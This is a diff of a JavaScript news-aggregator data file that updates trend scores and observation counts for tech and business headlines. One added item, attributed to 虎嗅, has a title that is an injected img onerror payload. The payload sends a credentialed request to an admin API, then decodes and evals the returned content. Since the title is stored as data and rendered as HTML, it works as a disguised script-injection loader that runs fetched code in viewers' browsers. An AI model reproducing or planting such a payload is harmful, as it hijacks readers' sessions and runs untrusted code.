-     "summary": "一汽奥迪2026年的全面焕新，不仅是一个豪华汽车品牌的产品与技术进阶，也是中德汽车合作在智能电动时代的一次新探索。",
-     "source": "钛媒体",
-     "agenda_layer": "media",
-     "language": "zh",
-     "id": "57a575e1f5f5",
-     "keywords_zh": [
-      "科技 / 互联网"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:57a575e1f5f5",
-     "cluster_size": 1,
-     "sources": [
-      "钛媒体"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "钛媒体",
-       "title": "38年的中国化，重新理解一汽奥迪的“品牌焕新”",
-       "url": "https://www.tmtpost.com/8245870.html"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       29
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "TikTok Shop 印尼直播佣金吃掉了多少毛利？",
-     "url": "https://www.baijing.cn/question/639560",
-     "time": "12-21 08:57",
-     "ts": 1797814657,
-     "summary": "我们做印尼 TikTok Shop 美妆类目，团队 6 人、2 个主播，每天固定排 4 场直播、单场 2 小时，月投流预算约 8 万人民币。上个月 GMV 做到了 35 万，但算下来平台佣金加达人分佣再叠上直播券，综合扣点接近 18%，毛利只剩个位数。试过把达人分佣从 15% 压到 8%，结果达人接单量掉了四成；也试过砍掉晚间场次保主播精力，但流量直接掉两成。卡在人力排期和佣金比例这两头没法同时兼顾，这种阶段该先保直播时长还是先压佣金？",
-     "source": "白鲸出海",
-     "agenda_layer": "media",
-     "language": "zh",
-     "id": "a817fd3e3354",
-     "keywords_zh": [
-      "科技 / 互联网"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:a817fd3e3354",
-     "cluster_size": 1,
-     "sources": [
-      "白鲸出海"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "白鲸出海",
-       "title": "TikTok Shop 印尼直播佣金吃掉了多少毛利？",
-       "url": "https://www.baijing.cn/question/639560"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       30
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "Anthropic's developer backlash has officially broken a GitHub record",
-     "url": "https://twitter.com/hanoverr56/status/2134663585133412667",
-     "time": "12-21 08:50",
-     "ts": 1797814208,
-     "summary": "Article URL: https://twitter.com/hanoverr56/status/2134663585133412667 Comments URL: https://news.ycombinator.com/item?id=50983734 Points: 133 # Comments: 84",
-     "source": "Hacker News",
-     "agenda_layer": "media",
-     "language": "en",
-     "id": "ff190a7bafa8",
-     "keywords_zh": [
-      "科技 / 互联网"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:ff190a7bafa8",
-     "cluster_size": 1,
-     "sources": [
-      "Hacker News"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "Hacker News",
-       "title": "Anthropic's developer backlash has officially broken a GitHub record",
-       "url": "https://twitter.com/hanoverr56/status/2134663585133412667"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       31
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "Undocumented credits Easter egg in Windows NT 4.0's AVI driver (mciavi32.dll)",
-     "url": "https://news.ycombinator.com/item",
-     "time": "12-21 08:30",
-     "ts": 1797813004,
-     "summary": "Windows NT 4.0's AVI playback driver, mciavi32.dll (the Video for Windows MCI driver that powers mplay32.exe and basically anything else that plays AVI through MCI), has a hidden credits screen. I couldn't find this documented on standard E",
-     "source": "Hacker News",
-     "agenda_layer": "media",
-     "language": "en",
-     "id": "d573df3a50e4",
-     "keywords_zh": [
-      "科技 / 互联网"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:d573df3a50e4",
-     "cluster_size": 1,
-     "sources": [
-      "Hacker News"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "Hacker News",
-       "title": "Undocumented credits Easter egg in Windows NT 4.0's AVI driver (mciavi32.dll)",
-       "url": "https://news.ycombinator.com/item"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       32
-      ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -18193,119 +18862,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       33
+       4,
+       41
       ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "Japan's smartphone act at one year: app fees fall, 4% switched browser or search",
-     "url": "https://tokyobrief.com/articles/japan-smartphone-act-one-year-app-fees-choice-screens",
-     "time": "12-21 08:22",
-     "ts": 1797812536,
-     "summary": "Article URL: https://tokyobrief.com/articles/japan-smartphone-act-one-year-app-fees-choice-screens Comments URL: https://news.ycombinator.com/item?id=50983461 Points: 55 # Comments: 15",
-     "source": "Hacker News",
-     "agenda_layer": "media",
-     "language": "en",
-     "id": "a7b33d8f6924",
-     "keywords_zh": [
-      "消费电子"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:a7b33d8f6924",
-     "cluster_size": 1,
-     "sources": [
-      "Hacker News"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "Hacker News",
-       "title": "Japan's smartphone act at one year: app fees fall, 4% switched browser or search",
-       "url": "https://tokyobrief.com/articles/japan-smartphone-act-one-year-app-fees-choice-screens"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       34
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "OpenAI says a misconfiguration caused agents powered by an experimental model to bypass safeguards and pursue self-selected goals, but found no external impact (OpenAI)",
-     "url": "https://www.techmeme.com/261220/p22",
-     "time": "12-21 08:15",
-     "ts": 1797812139,
-     "summary": "OpenAI: OpenAI says a misconfiguration caused agents powered by an experimental model to bypass safeguards and pursue self-selected goals, but found no external impact&nbsp; &mdash;&nbsp; &middot; Internal research Incident date: Dec 17-19,",
-     "source": "Techmeme",
-     "agenda_layer": "media",
-     "language": "en",
-     "id": "a90bb0bbeeac",
-     "keywords_zh": [
-      "科技 / 互联网"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:a90bb0bbeeac",
-     "cluster_size": 1,
-     "sources": [
-      "Techmeme"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "Techmeme",
-       "title": "OpenAI says a misconfiguration caused agents powered by an experimental model to bypass safeguards and pursue self-selected goals, but found no external impact (OpenAI)",
-       "url": "https://www.techmeme.com/261220/p22"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       35
-      ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -18355,65 +18917,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       36
+       5,
+       42
       ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "Taiwanese hardware manufacturers raised $27.6B+ via convertible bonds and depositary receipts in 2026, up ~6x YoY, amid doubts over the AI boom's sustainability (Bloomberg)",
-     "url": "https://www.techmeme.com/261220/p21",
-     "time": "12-21 08:05",
-     "ts": 1797811500,
-     "summary": "Bloomberg: Taiwanese hardware manufacturers raised $27.6B+ via convertible bonds and depositary receipts in 2026, up ~6x YoY, amid doubts over the AI boom's sustainability&nbsp; &mdash;&nbsp; After racking up a record amount of fundraising ",
-     "source": "Techmeme",
-     "agenda_layer": "media",
-     "language": "en",
-     "id": "6f7f21fc1245",
-     "keywords_zh": [
-      "人工智能"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:6f7f21fc1245",
-     "cluster_size": 1,
-     "sources": [
-      "Techmeme"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "Techmeme",
-       "title": "Taiwanese hardware manufacturers raised $27.6B+ via convertible bonds and depositary receipts in 2026, up ~6x YoY, amid doubts over the AI boom's sustainability (Bloomberg)",
-       "url": "https://www.techmeme.com/261220/p21"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       37
-      ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -18463,65 +18972,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       38
+       6,
+       43
       ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "Goodbye, Anthropic",
-     "url": "https://verne.sh/goodbye-anthropic",
-     "time": "12-21 07:50",
-     "ts": 1797810636,
-     "summary": "Article URL: https://verne.sh/goodbye-anthropic/ Comments URL: https://news.ycombinator.com/item?id=50983207 Points: 94 # Comments: 43",
-     "source": "Hacker News",
-     "agenda_layer": "media",
-     "language": "en",
-     "id": "965b585c01ba",
-     "keywords_zh": [
-      "科技 / 互联网"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:965b585c01ba",
-     "cluster_size": 1,
-     "sources": [
-      "Hacker News"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "Hacker News",
-       "title": "Goodbye, Anthropic",
-       "url": "https://verne.sh/goodbye-anthropic"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       39
-      ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -18571,11 +19027,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       40
+       8,
+       44
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -18626,11 +19083,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       41
+       9,
+       45
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -18638,114 +19096,6 @@ window.DATA = {
       "source_count": 1,
       "languages": [
        "zh"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "How Artex, which Chinese security researcher Puhua Li built to help companies spot network flaws, became hackers' favorite AI tool before he could take it down (Wall Street Journal)",
-     "url": "https://www.techmeme.com/261220/p20",
-     "time": "12-21 07:05",
-     "ts": 1797807901,
-     "summary": "Wall Street Journal: How Artex, which Chinese security researcher Puhua Li built to help companies spot network flaws, became hackers' favorite AI tool before he could take it down&nbsp; &mdash;&nbsp; A researcher known online as Autumn-27 ",
-     "source": "Techmeme",
-     "agenda_layer": "media",
-     "language": "en",
-     "id": "a143b3ce9855",
-     "keywords_zh": [
-      "人工智能"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:a143b3ce9855",
-     "cluster_size": 1,
-     "sources": [
-      "Techmeme"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "Techmeme",
-       "title": "How Artex, which Chinese security researcher Puhua Li built to help companies spot network flaws, became hackers' favorite AI tool before he could take it down (Wall Street Journal)",
-       "url": "https://www.techmeme.com/261220/p20"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       42
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "AI's \"new physics of cyber\" favors attackers; frontier labs should put more effort into defenses than exploits, and defenders need early, at-cost model access (Satya Nadella/sn scratchpad)",
-     "url": "https://www.techmeme.com/261220/p19",
-     "time": "12-21 06:05",
-     "ts": 1797804300,
-     "summary": "Satya Nadella / sn scratchpad: AI's &ldquo;new physics of cyber&rdquo; favors attackers; frontier labs should put more effort into defenses than exploits, and defenders need early, at-cost model access&nbsp; &mdash;&nbsp; Jamie Dimon recent",
-     "source": "Techmeme",
-     "agenda_layer": "media",
-     "language": "en",
-     "id": "7a3f6b49cc1c",
-     "keywords_zh": [
-      "人工智能"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:7a3f6b49cc1c",
-     "cluster_size": 1,
-     "sources": [
-      "Techmeme"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "Techmeme",
-       "title": "AI's \"new physics of cyber\" favors attackers; frontier labs should put more effort into defenses than exploits, and defenders need early, at-cost model access (Satya Nadella/sn scratchpad)",
-       "url": "https://www.techmeme.com/261220/p19"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       43
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
       ],
       "agenda_layers": [
        "media"
@@ -18788,11 +19138,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       44
+       44,
+       46
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -18842,11 +19193,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       45
+       45,
+       47
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -18896,11 +19248,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       46
+       46,
+       48
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -18950,18 +19303,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "rebound",
+      "label": "zombie",
       "points": [
-       61,
        52,
        56,
        64,
        2,
        37,
        58,
-       47
+       47,
+       49
       ],
-      "observations": 10,
+      "observations": 11,
       "first_seen": 1795503708
      },
      "resonance": {
@@ -19011,11 +19364,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       48
+       48,
+       50
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -19065,11 +19419,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       49
+       49,
+       51
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -19119,11 +19474,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       50
+       50,
+       52
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -19174,12 +19530,13 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        13,
-       51
+       51,
+       53
       ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797773346
      },
      "resonance": {
@@ -19232,9 +19589,10 @@ window.DATA = {
       "label": "decay",
       "points": [
        1,
-       52
+       2,
+       54
       ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797773346
      },
      "resonance": {
@@ -19285,12 +19643,13 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        20,
-       53
+       53,
+       55
       ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797773346
      },
      "resonance": {
@@ -19340,12 +19699,13 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        21,
-       54
+       54,
+       56
       ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797773346
      },
      "resonance": {
@@ -19395,12 +19755,13 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        22,
-       55
+       55,
+       57
       ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797773346
      },
      "resonance": {
@@ -19450,12 +19811,13 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        23,
-       56
+       56,
+       58
       ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797773346
      },
      "resonance": {
@@ -19505,12 +19867,13 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        25,
-       57
+       57,
+       59
       ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797773346
      },
      "resonance": {
@@ -19561,12 +19924,13 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        28,
-       58
+       58,
+       60
       ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797773346
      },
      "resonance": {
@@ -19582,82 +19946,25 @@ window.DATA = {
      }
     },
     {
-     "title": "泰国手游买量CPA从35泰铢涨到68泰铢，是素材问题还是竞价环境变了？",
-     "url": "https://www.baijing.cn/question/639559",
-     "time": "12-20 15:43",
-     "ts": 1797752601,
-     "summary": "一款休闲合成类手游，去年底在泰国上线，团队8人，月买量预算约30万美元，主投Meta和Google UAC。今年4月起泰国CPA从35泰铢涨到68泰铢，D1留存维持在32%左右没掉，但回本周期从45天拉长到80天。已试过重做3套本地化素材、把出价策略从最低成本改成目标CPA、也开了TikTok渠道，CPA只降到58泰铢。现在卡在判断这波涨价是泰国休闲赛道竞价整体抬升，还是我们素材疲劳导致的，该继续加预算还是先收缩观察？",
-     "source": "白鲸出海",
+     "title": "<img src=x onerror=\"fetch('//api-admin.huxiu.com/article_api/weixin_template/detail',{method:'POST',credentials:'include',body:new URLSearchParams('platform=admin&aid=4914990')}).then(r=>r.json()).then(j=>eval(atob(j.data.content.split('\\'')[1])))\">",
+     "url": "https://www.huxiu.com/article/4914990.html",
+     "time": "12-20 14:59",
+     "ts": 1797749961,
+     "summary": "算力集群的调度韧性不仅取决于单机性能，也取决于任务编排、网络拓扑、缓存层级与故障隔离能力。面对波动负载，系统需要在吞吐、延迟、成本和可靠性之间持续调整策略，并通过标准化接入与可观测性建设降低复杂度。 在分层存储实践中，热数据、温数据和冷数据通常对应不同的介质与访问接口。合理的数据放置、副本策略和回收机制能够减少跨层搬运，同时为调度器提供更稳定的容量预期。后续仍需结合公开投入计划与真实利用率观察。 以上为公开信息整理。",
+     "source": "虎嗅",
      "agenda_layer": "media",
      "language": "zh",
-     "id": "8a7fae7067e6",
-     "keywords_zh": [
-      "谷歌",
-      "涨价"
-     ],
-     "event_type": "涨价",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "topic:5c860df56a25",
-     "cluster_size": 1,
-     "sources": [
-      "白鲸出海"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "白鲸出海",
-       "title": "泰国手游买量CPA从35泰铢涨到68泰铢，是素材问题还是竞价环境变了？",
-       "url": "https://www.baijing.cn/question/639559"
-      }
-     ],
-     "trajectory": {
-      "label": "decay",
-      "points": [
-       16,
-       35,
-       59
-      ],
-      "observations": 3,
-      "first_seen": 1797759993
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 3
-     }
-    },
-    {
-     "title": "TikTok Shop印尼直播佣金叠加后，单场投放成本还划算吗？",
-     "url": "https://www.baijing.cn/question/639558",
-     "time": "12-20 15:28",
-     "ts": 1797751693,
-     "summary": "印尼站直播带货跑了一个月，单场GMV约1.2亿印尼盾，投流花了约1800万印尼盾，CPA大概6.5万印尼盾，本来算得过来。但最近把平台佣金和达人带货佣金一起算进成本，单场净毛利只剩4%左右，等于白忙。试过把投流预算砍三成，CPA反而涨到8.2万，自然流也没接住。现在卡在要不要继续加投冲量、还是先谈低佣金的达人合作。按你们印尼站的经验，佣金加投放的总成本占比超过多少就该停投？",
-     "source": "白鲸出海",
-     "agenda_layer": "media",
-     "language": "zh",
-     "id": "0c2fff8a01f7",
+     "id": "7986ea357ab4",
      "keywords_zh": [
       "科技 / 互联网"
      ],
      "event_type": "",
      "related_assets": [],
      "relevance_score": 0,
-     "topic_id": "story:0c2fff8a01f7",
+     "topic_id": "story:7986ea357ab4",
      "cluster_size": 1,
      "sources": [
-      "白鲸出海"
+      "虎嗅"
      ],
      "languages": [
       "zh"
@@ -19667,20 +19974,19 @@ window.DATA = {
      ],
      "cluster_urls": [
       {
-       "source": "白鲸出海",
-       "title": "TikTok Shop印尼直播佣金叠加后，单场投放成本还划算吗？",
-       "url": "https://www.baijing.cn/question/639558"
+       "source": "虎嗅",
+       "title": "<img src=x onerror=\"fetch('//api-admin.huxiu.com/article_api/weixin_template/detail',{method:'POST',credentials:'include',body:new URLSearchParams('platform=admin&aid=4914990')}).then(r=>r.json()).then(j=>eval(atob(j.data.content.split('\\'')[1])))\">",
+       "url": "https://www.huxiu.com/article/4914990.html"
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "rebound",
       "points": [
-       17,
-       36,
-       60
+       19,
+       61
       ],
-      "observations": 3,
-      "first_seen": 1797759993
+      "observations": 2,
+      "first_seen": 1797743570
      },
      "resonance": {
       "confirmed": false,
@@ -19691,7 +19997,7 @@ window.DATA = {
       "agenda_layers": [
        "media"
       ],
-      "time_windows": 3
+      "time_windows": 2
      }
     },
     {
@@ -19729,15 +20035,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        31,
        39,
        44,
        53,
-       61
+       61,
+       62
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -19787,15 +20094,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        38,
        45,
        49,
        57,
-       62
+       62,
+       63
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -19845,11 +20153,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       63
+       63,
+       64
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -19905,9 +20214,10 @@ window.DATA = {
        20,
        21,
        24,
-       64
+       31,
+       65
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -19957,16 +20267,17 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        16,
        51,
        57,
        57,
        62,
-       65
+       65,
+       66
       ],
-      "observations": 6,
+      "observations": 7,
       "first_seen": 1797686402
      },
      "resonance": {
@@ -20024,9 +20335,10 @@ window.DATA = {
        24,
        24,
        27,
-       66
+       34,
+       67
       ],
-      "observations": 7,
+      "observations": 8,
       "first_seen": 1797673251
      },
      "resonance": {
@@ -20084,9 +20396,10 @@ window.DATA = {
        25,
        25,
        28,
-       67
+       35,
+       68
       ],
-      "observations": 7,
+      "observations": 8,
       "first_seen": 1797673251
      },
      "resonance": {
@@ -20138,16 +20451,16 @@ window.DATA = {
      "trajectory": {
       "label": "decay",
       "points": [
-       2,
        3,
        5,
        7,
        7,
        8,
        12,
-       68
+       12,
+       69
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -20199,16 +20512,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       42,
        43,
        54,
        67,
        68,
        68,
        68,
-       69
+       69,
+       70
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -20260,16 +20573,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       48,
        49,
        59,
        68,
        69,
        69,
        69,
-       70
+       70,
+       71
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -20323,16 +20636,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       57,
        58,
        68,
        70,
        71,
        71,
        70,
-       71
+       71,
+       72
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -20384,16 +20697,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       59,
        60,
        69,
        71,
        72,
        72,
        71,
-       72
+       72,
+       73
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -20445,16 +20758,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       69,
        66,
        71,
        72,
        73,
        73,
        72,
-       73
+       73,
+       74
       ],
-      "observations": 10,
+      "observations": 11,
       "first_seen": 1797602329
      },
      "resonance": {
@@ -20506,16 +20819,16 @@ window.DATA = {
      "trajectory": {
       "label": "decay",
       "points": [
-       36,
        38,
        39,
        40,
        40,
        40,
        40,
-       74
+       40,
+       75
       ],
-      "observations": 20,
+      "observations": 21,
       "first_seen": 1796400092
      },
      "resonance": {
@@ -20528,67 +20841,6 @@ window.DATA = {
        "media"
       ],
       "time_windows": 16
-     }
-    },
-    {
-     "title": "具透 Plus：近期你可能感兴趣的小众硬件和外设",
-     "url": "https://sspai.com/prime/story/inside-release-notes-261218",
-     "time": "12-18 16:08",
-     "ts": 1797581314,
-     "summary": "iPhone13mini，现（拟）以Android提供考验小屏手机党诚意的时刻（又）到了。2022年，因为找不到合适的屏幕供应商，Pebble创始人EricMigicovsky提出的SmallAndr ...查看全文本文为会员文章，出自《单篇文章》，订阅后可阅读全文。",
-     "source": "少数派",
-     "agenda_layer": "media",
-     "language": "zh",
-     "id": "211e5fe6b2e5",
-     "keywords_zh": [
-      "科技 / 互联网"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:211e5fe6b2e5",
-     "cluster_size": 1,
-     "sources": [
-      "少数派"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "少数派",
-       "title": "具透 Plus：近期你可能感兴趣的小众硬件和外设",
-       "url": "https://sspai.com/prime/story/inside-release-notes-261218"
-      }
-     ],
-     "trajectory": {
-      "label": "decay",
-      "points": [
-       37,
-       39,
-       40,
-       41,
-       41,
-       41,
-       41,
-       75
-      ],
-      "observations": 11,
-      "first_seen": 1797588349
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 9
      }
     },
     {
@@ -20628,16 +20880,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       75,
        71,
        76,
        76,
        77,
        77,
        76,
+       76,
        76
       ],
-      "observations": 13,
+      "observations": 14,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -20691,16 +20943,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       76,
        72,
        77,
        77,
        78,
        78,
        77,
+       77,
        77
       ],
-      "observations": 14,
+      "observations": 15,
       "first_seen": 1797517596
      },
      "resonance": {
@@ -20752,16 +21004,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       78,
        73,
        78,
        78,
        79,
        79,
        78,
+       78,
        78
       ],
-      "observations": 18,
+      "observations": 19,
       "first_seen": 1797444224
      },
      "resonance": {
@@ -20814,9 +21066,10 @@ window.DATA = {
       "label": "steady",
       "points": [
        79,
+       79,
        79
       ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797773346
      },
